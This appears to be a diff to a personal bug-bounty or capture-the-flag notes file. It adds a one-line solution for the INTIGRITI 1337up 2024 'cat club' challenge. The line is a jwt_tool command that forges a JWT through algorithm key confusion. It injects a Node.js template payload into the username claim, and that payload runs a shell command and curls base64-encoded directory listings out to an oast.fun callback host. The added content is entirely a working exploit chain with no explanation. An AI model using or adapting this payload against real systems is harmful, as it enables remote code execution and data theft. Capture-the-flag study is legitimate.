@@ -68,3 +68,6 @@ Commands:
     ```sh
     cat request.txt | socat - openssl:www.bugbountytraining.com:443,commonname=www.bugbountytraining.com > test.html && open -a Firefox test.html
     ```
+
+INTIGRITI 1337up 2024 *cat club*.
+- ./jwt_tool.py -r request.txt -X k -pk public.key -I -pc username -pv "#{function(){localLoad=global.process.mainModule.constructor._load;sh=localLoad(\"child_process\").exec('curl https://cstlob08cumtciu1c120pntk5xenz99i6.oast.fun?=\`ls /|base64\`')}()}"
